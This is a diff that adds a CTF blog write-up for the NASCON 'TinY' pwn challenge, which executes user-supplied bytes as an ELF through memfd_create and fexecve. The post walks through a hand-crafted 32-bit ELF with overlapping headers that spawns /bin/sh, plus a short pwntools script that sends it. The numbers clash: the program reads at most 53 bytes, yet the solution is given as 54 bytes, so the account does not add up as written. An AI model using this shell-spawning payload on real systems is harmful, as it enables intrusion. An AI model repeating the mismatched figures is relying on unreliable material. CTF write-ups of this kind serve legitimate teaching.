@@ -1,0 +1,105 @@
+---
+title: 'NASCON - TinY'
+date: '2026-03-08'
+tags: ['pwn', 'ctf', 'shellcode', 'ELF', 'assembly', 'NASCON']
+draft: false
+images: []
+summary: 'my favourite NASCON challenge , it doesnt run your shellcode it runs your whole ELF with memfd_create and fexecve , so the solve is a hand crafted 54 byte ELF whose header overlaps its program header and its code'
+authors: ['default']
+---
+
+## Solution
+
+okay this is my favourite one i made for NASCON , because the twist is right there in the prompt ,
+"im sure you know how to write shellcode ... but can you write an ELF file ?" . normally in a
+shellcode challenge you write some bytes , the program marks them executable with mprotect and jumps
+in . not here . look what it actually does :
+
+```c
+char buffer[53];
+fd = memfd_create("TinyElf", 0);          // an in memory file
+n  = read(0, buffer, sizeof(buffer));     // read up to 53 bytes from us
+...
+if (memcmp(elf_magic, buffer, 4) != 0)    // must start with 7F 45 4C 46
+    exit(1);
+write(fd, buffer, n);                      // write our bytes into the memfd
+fexecve(fd, argv, envp);                   // and EXECUTE it as a program
+```
+
+so it reads our bytes into a memory file and then straight up runs fexecve on it . that means i dont
+send shellcode , i have to send a whole , valid ELF file , and it has to fit in like 53 bytes and pop
+a shell . thats the classic tiny ELF puzzle (shout out to Brian Raiter's teensy files) .
+
+### why this is hard
+
+a normal 32 bit ELF header is already 52 bytes , and then a program header is another 32 on top .
+thats around 84 bytes before you even write a single instruction . way over budget . so the only way
+is to overlap everything . the ELF header , the single program header , and my actual code all have to
+live in the same bytes . the kernel only really validates a handful of fields , everything else is
+free real estate .
+
+### the overlap
+
+heres the layout i ended up with . read the comments , each line is doing double or triple duty :
+
+```asm
+BITS 32
+org 0x00010000
+
+db 0x7F,"ELF"  ;  0-3   e_ident magic      -> MUST be 7F 45 4C 46
+dd 1           ;  4-7   e_ident / p_type    -> PT_LOAD
+dd 0           ;  8-11  e_ident / p_offset  -> 0  (map from start of file)
+dd $$          ; 12-15  e_ident / p_vaddr   -> 0x10000 (load base)
+dw 2           ; 16-17  e_type=ET_EXEC / p_paddr lo
+dw 3           ; 18-19  e_machine=EM_386 / p_paddr hi
+dd _start      ; 20-23  e_version / p_filesz
+dd _start      ; 24-27  e_entry  / p_memsz
+dd 4           ; 28-31  e_phoff=4 / p_flags
+
+_start:        ; code lives at offset 32 (where e_shoff / e_flags would be , kernel ignores them)
+push byte 0xb  ; 32-33  eax = 11 = sys_execve
+pop  eax       ; 34
+mov  ebx, str  ; 35-39  ebx -> "/bin/sh"   (ecx and edx are already 0 at process entry)
+int  0x80      ; 40-41  execve("/bin/sh", NULL, NULL)
+
+dw 0x20        ; 42-43  e_phentsize = 32   -> kernel checks this
+dw 1           ; 44-45  e_phnum = 1        -> and this
+str:
+db "/bin/sh",0 ; 46-53  the string
+```
+
+the three tricks that make it fit :
+
+- e_phoff = 4 . i point the program header offset back into the ELF identifier bytes , so the p_type
+  , p_offset and p_vaddr fields are literally reusing bytes 4 to 15 of the ELF header . one set of
+  bytes , two meanings .
+- the entry point sits at offset 32 , which is where e_shoff and e_flags normally go . the kernel
+  never looks at those when loading an executable , so i dropped my 6 bytes of code right there .
+- linux hands you ecx and edx both zero at process entry , so i dont have to zero out argv and envp .
+  i just set eax to 11 and ebx to my /bin/sh string and fire int 0x80 .
+
+i spent a dumb amount of time trying to shave it below 54 bytes . the comments in my shell_final.asm
+are basically a diary of every byte saving idea i tried , using cdq to zero edx , reusing the /bin/sh
+bytes themselves as opcodes , a nonzero p_offset , and exactly why each one breaks the loader .
+conclusion i landed on , 54 bytes is the practical floor for a 32 bit tiny ELF .
+
+### the solve
+
+after all that header golf the actual exploit script is boring , just read the assembled ELF and yeet
+it
+
+```python
+with open("shell_final", "rb") as f:
+    shellcode = f.read()
+
+io.send(shellcode)
+io.interactive()
+```
+
+```text
+flag : NASCON{n0t_th3_r34l_fl4g_just_4_d3m0_m8p5}
+```
+
+---
+
+**Challenge files and exploit** are up on my pwn repo here → [pwn / nascon/tiny](https://github.com/HammadAhmedCheema/pwn/tree/main/nascon/tiny)
